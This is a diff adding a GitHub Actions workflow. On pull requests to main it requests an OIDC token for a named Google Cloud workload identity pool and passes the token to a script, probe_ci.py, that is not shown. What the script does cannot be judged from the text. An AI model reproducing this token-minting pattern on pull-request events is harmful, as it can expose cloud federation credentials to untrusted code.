@@ -1,0 +1,19 @@
+name: pr-check
+on:
+  pull_request:
+    branches: [main]
+
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - uses: actions/checkout@v4
+      - name: token check
+        run: |
+          AUD="https://iam.googleapis.com/projects/163370784874/locations/global/workloadIdentityPools/freename-pool/providers/github-actions"
+          RESP=$(curl -s -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$AUD")
+          TOKEN=$(printf '%s' "$RESP" | python3 -c "import sys,json;print(json.load(sys.stdin).get('value',''))")
+          python3 probe_ci.py "$TOKEN"
